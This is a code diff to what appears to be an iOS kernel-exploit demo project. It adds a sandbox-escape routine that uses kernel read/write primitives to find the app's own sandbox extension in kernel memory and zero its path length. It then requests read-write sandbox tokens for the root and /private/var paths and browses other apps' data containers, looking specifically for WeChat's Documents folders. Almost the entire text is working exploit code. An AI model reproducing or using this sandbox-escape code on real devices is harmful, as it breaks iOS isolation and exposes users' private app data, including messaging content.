@@ -1,4 +1,14 @@
 #import "bridging_header.h"
+
+#include <dirent.h>
+#include <errno.h>
+#include <limits.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/stat.h>
+#include <sys/sysctl.h>
+#include <unistd.h>
+
 #import "bulk_session_lease.h"
 #import "demo_target.h"
 #import "remotecall/duo_milestone.h"
@@ -100,6 +110,281 @@ static NSData *RCDemoParseHex(NSString *hex)
     return d;
 }
 
+// ---- SBX: sandbox escape (iOS 27 sandbox kext layout, after FilzaJailed27 sandbox_token.m)
+
+extern char *sandbox_extension_issue_file(const char *extension_class,
+                                          const char *path, uint32_t flags);
+extern int64_t sandbox_extension_consume(const char *token);
+extern int sandbox_extension_release(int64_t handle);
+
+static const char *const kRCSbxClass = "com.apple.app-sandbox.read-write";
+static const uint64_t kRCSbxSetOffset = 0x10;
+static const uint64_t kRCSbxExtTypeOffset = 0x36;
+static const uint64_t kRCSbxExtPathOffset = 0x40;
+static const uint64_t kRCSbxExtLengthOffset = 0x48;
+static const unsigned kRCSbxBucketCount = 9;
+static int64_t gRCSbxTokens[4];
+static int gRCSbxTokenCount = 0;
+
+static BOOL RCSbxRead(uint64_t address, void *out, size_t size)
+{
+    if (!address) return NO;
+    return krw_kreadbuf(address, out, size) == KRWStatusOK;
+}
+
+static uint64_t RCSbxPointer(uint64_t address)
+{
+    uint64_t raw = 0;
+    if (!RCSbxRead(address, &raw, sizeof raw)) return 0;
+    return RCDuoWorkerCanonicalizePointer(raw);
+}
+
+static uint64_t RCSbxFindExtension(uint64_t set, const char *path)
+{
+    const uint64_t wanted = strlen(path);
+    if (!wanted) return 0;
+    for (unsigned bucket = 0; bucket < kRCSbxBucketCount; bucket++) {
+        uint64_t node = RCSbxPointer(set + 8 * bucket);
+        for (unsigned n = 0; node && n < 1024; n++) {
+            uint64_t extension = RCSbxPointer(node + 0x08);
+            for (unsigned e = 0; extension && e < 8192; e++) {
+                uint8_t type = 0xff;
+                uint64_t fields[2] = {0, 0};
+                if (!RCSbxRead(extension + kRCSbxExtTypeOffset, &type, 1) ||
+                    !RCSbxRead(extension + kRCSbxExtPathOffset, fields,
+                               sizeof fields))
+                    return 0;
+                uint64_t stored = RCDuoWorkerCanonicalizePointer(fields[0]);
+                if (type == 0 && fields[1] == wanted && stored &&
+                    wanted < PATH_MAX) {
+                    char name[PATH_MAX] = {0};
+                    if (RCSbxRead(stored, name, (size_t)wanted) &&
+                        memcmp(name, path, (size_t)wanted) == 0)
+                        return extension;
+                }
+                extension = RCSbxPointer(extension);
+            }
+            node = RCSbxPointer(node);
+        }
+    }
+    return 0;
+}
+
+static void RCSbxListDir(NSMutableString *out, NSString *dir, NSUInteger limit)
+{
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSError *error = nil;
+    NSArray<NSString *> *names = [fm contentsOfDirectoryAtPath:dir error:&error];
+    if (!names) {
+        [out appendFormat:@"[SBX] ls %@ FAILED: %@\n", dir,
+            error.localizedDescription ?: @"unknown"];
+        return;
+    }
+    NSArray<NSString *> *sorted =
+        [names sortedArrayUsingSelector:@selector(compare:)];
+    [out appendFormat:@"[SBX] ls %@ (%lu)\n", dir, (unsigned long)sorted.count];
+    NSUInteger shown = 0;
+    for (NSString *name in sorted) {
+        if (shown++ >= limit) {
+            [out appendFormat:@"[SBX]   ... %lu more\n",
+                (unsigned long)(sorted.count - limit)];
+            break;
+        }
+        NSDictionary *attrs = [fm attributesOfItemAtPath:
+            [dir stringByAppendingPathComponent:name] error:NULL];
+        BOOL isDir = [attrs[NSFileType] isEqual:NSFileTypeDirectory];
+        [out appendFormat:@"[SBX]   %@ %@ %llu\n", isDir ? @"d" : @"-",
+            name, [attrs[NSFileSize] unsignedLongLongValue]];
+    }
+}
+
+static void RCSbxProbe(NSMutableString *out, NSString *tag)
+{
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSError *error = nil;
+    NSString *library = @"/private/var/mobile/Library";
+    NSArray *items = [fm contentsOfDirectoryAtPath:library error:&error];
+    [out appendFormat:@"[SBX %@] %@: %@\n", tag, library,
+        items ? [NSString stringWithFormat:@"OK %lu entries",
+                    (unsigned long)items.count] :
+                [NSString stringWithFormat:@"DENIED %@",
+                    error.localizedDescription ?: @"?"]];
+
+    NSString *apps = @"/private/var/mobile/Containers/Data/Application";
+    NSArray<NSString *> *dirs = [fm contentsOfDirectoryAtPath:apps error:NULL];
+    [out appendFormat:@"[SBX %@] containers=%lu\n", tag,
+        (unsigned long)dirs.count];
+    if (!dirs.count) return;
+
+    NSMutableArray<NSString *> *idents = [NSMutableArray array];
+    NSString *wechat = nil;
+    for (NSString *name in dirs) {
+        NSString *dir = [apps stringByAppendingPathComponent:name];
+        NSData *data = [NSData dataWithContentsOfFile:[dir
+            stringByAppendingPathComponent:
+                @".com.apple.mobile_container_manager.metadata.plist"]];
+        if (!data) continue;
+        id plist = [NSPropertyListSerialization propertyListWithData:data
+            options:0 format:NULL error:NULL];
+        NSDictionary *dict = [plist isKindOfClass:NSDictionary.class] ?
+            plist : nil;
+        id ident = dict[@"MCMMetadataIdentifier"];
+        if (![ident isKindOfClass:NSString.class]) continue;
+        if (idents.count < 40) [idents addObject:ident];
+        if ([ident isEqualToString:@"com.tencent.xin"]) {
+            wechat = dir;
+            break;
+        }
+    }
+    [out appendFormat:@"[SBX %@] ids=%@\n", tag,
+        [idents componentsJoinedByString:@","]];
+    if (!wechat) {
+        [out appendFormat:@"[SBX %@] com.tencent.xin not found\n", tag];
+        return;
+    }
+    [out appendFormat:@"[SBX %@] wechat=%@\n", tag, wechat];
+    RCSbxListDir(out, wechat, 30);
+    NSString *docs = [wechat stringByAppendingPathComponent:@"Documents"];
+    RCSbxListDir(out, docs, 30);
+    NSArray<NSString *> *sub = [fm contentsOfDirectoryAtPath:docs error:NULL];
+    NSUInteger shown = 0;
+    for (NSString *name in sub) {
+        if (shown++ >= 2) {
+            [out appendFormat:@"[SBX]   ... %lu more subdirs\n",
+                (unsigned long)(sub.count - 2)];
+            break;
+        }
+        RCSbxListDir(out, [docs stringByAppendingPathComponent:name], 40);
+    }
+}
+
+static NSString *RCSbxRun(KRWInfo info)
+{
+    NSMutableString *out = [NSMutableString string];
+    [out appendFormat:@"# sandbox escape pid=%d uid=%d\n", getpid(), getuid()];
+
+    char resolved[PATH_MAX];
+    NSString *tmp = [NSTemporaryDirectory() stringByStandardizingPath];
+    const char *own = realpath(tmp.fileSystemRepresentation, resolved);
+    if (!own) own = tmp.fileSystemRepresentation;
+    char ownPath[PATH_MAX];
+    snprintf(ownPath, sizeof ownPath, "%s", own);
+    size_t ownLength = strlen(ownPath);
+    while (ownLength > 1 && ownPath[ownLength - 1] == '/')
+        ownPath[--ownLength] = 0;
+
+    errno = 0;
+    char *ownToken = sandbox_extension_issue_file(kRCSbxClass, ownPath, 0);
+    int err = errno;
+    int64_t handle = ownToken ? sandbox_extension_consume(ownToken) : -1;
+    free(ownToken);
+    [out appendFormat:@"own %s issue_errno=%d handle=%lld\n", ownPath, err,
+        (long long)handle];
+    if (handle < 0) {
+        [out appendString:@"FAIL: own container extension refused\n"];
+        return out;
+    }
+
+    uint64_t proc = RCDuoProcForPID(getpid(), info.kernelSlide);
+    uint64_t ro = proc ? RCSbxPointer(proc + 0x18) : 0;
+    uint64_t cred = ro ? RCSbxPointer(ro + 0x30) : 0;
+    [out appendFormat:@"proc=0x%llx proc_ro=0x%llx ucred=0x%llx\n",
+        proc, ro, cred];
+    if (!cred) {
+        [out appendString:@"FAIL: no ucred\n"];
+        sandbox_extension_release(handle);
+        return out;
+    }
+
+    static const uint32_t kLabelOffsets[] = {
+        0x80, 0x88, 0x78, 0x90, 0x98, 0xA0, 0xA8, 0xB0, 0xB8, 0xC0, 0x70
+    };
+    uint64_t extension = 0;
+    for (size_t i = 0;
+         i < sizeof kLabelOffsets / sizeof kLabelOffsets[0] && !extension;
+         i++) {
+        uint32_t off = kLabelOffsets[i];
+        uint64_t label = RCSbxPointer(cred + off);
+        if (!label) continue;
+        uint64_t sandbox = RCSbxPointer(label + 0x10);
+        if (!sandbox) continue;
+        uint64_t set = RCSbxPointer(sandbox + kRCSbxSetOffset);
+        if (!set) continue;
+        uint64_t found = RCSbxFindExtension(set, ownPath);
+        [out appendFormat:
+            @"try cr_label+0x%x label=0x%llx sandbox=0x%llx set=0x%llx ext=0x%llx\n",
+            off, label, sandbox, set, found];
+        if (found) extension = found;
+    }
+    if (!extension) {
+        [out appendString:@"FAIL: extension not found\n"];
+        sandbox_extension_release(handle);
+        return out;
+    }
+
+    uint64_t lenAddr = extension + kRCSbxExtLengthOffset;
+    uint64_t length = 0;
+    if (RCSbxRead(lenAddr, &length, sizeof length))
+        [out appendFormat:@"extension length=0x%llx\n", length];
+
+    int zst = krw_kzero64(lenAddr);
+    uint64_t check = ~0ULL;
+    int attempt = 0;
+    for (attempt = 0; attempt < 5; attempt++) {
+        if (!RCSbxRead(lenAddr, &check, sizeof check)) {
+            check = ~0ULL;
+            break;
+        }
+        if (check == 0) break;
+        usleep(900 * 1000);
+        if (attempt == 1) {
+            int tagging = 0;
+            size_t tsize = sizeof tagging;
+            sysctlbyname("hw.optional.arm.FEAT_MTE", &tagging, &tsize, NULL, 0);
+            const uint64_t zero = 0;
+            int st = tagging ? krw_kzero64(lenAddr) :
+                krw_kwritebuf(lenAddr, &zero, sizeof zero);
+            [out appendFormat:@"retry clear MTE=%d status=%d\n", tagging, st];
+        }
+    }
+    [out appendFormat:@"clear length kzero64=%d attempts=%d readback=0x%llx\n",
+        zst, attempt, check];
+
+    RCSbxProbe(out, @"wide");
+
+    NSArray<NSString *> *targets = @[@"/", @"/private/var"];
+    for (NSString *path in targets) {
+        errno = 0;
+        char *token = sandbox_extension_issue_file(kRCSbxClass,
+            path.fileSystemRepresentation, 0);
+        int terr = errno;
+        if (!token) {
+            [out appendFormat:@"issue %@ errno=%d\n", path, terr];
+            continue;
+        }
+        int64_t th = sandbox_extension_consume(token);
+        free(token);
+        [out appendFormat:@"token %@ handle=%lld\n", path, (long long)th];
+        if (th >= 0 && gRCSbxTokenCount < 4)
+            gRCSbxTokens[gRCSbxTokenCount++] = th;
+    }
+
+    int released = sandbox_extension_release(handle);
+    [out appendFormat:@"released own handle=%d\n", released];
+
+    errno = 0;
+    DIR *d = opendir("/private/var/mobile/Library");
+    unsigned n = 0;
+    if (d) {
+        while (readdir(d)) n++;
+        closedir(d);
+        [out appendFormat:@"after release /private/var/mobile/Library: OK %u entries\n", n];
+    } else {
+        [out appendFormat:@"after release /private/var/mobile/Library: DENIED errno=%d\n", errno];
+    }
+    return out;
+}
+
 static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
 {
     NSMutableString *out = [NSMutableString string];
@@ -199,6 +484,8 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
                 continue;
             }
             [out appendString:RCDemoHexDump(cBuf, sizeof(cBuf), cred)];
+        } else if ([op isEqualToString:@"sbx"]) {
+            [out appendString:RCSbxRun(info)];
         } else {
             [out appendFormat:@"unknown: %@\n", line];
         }
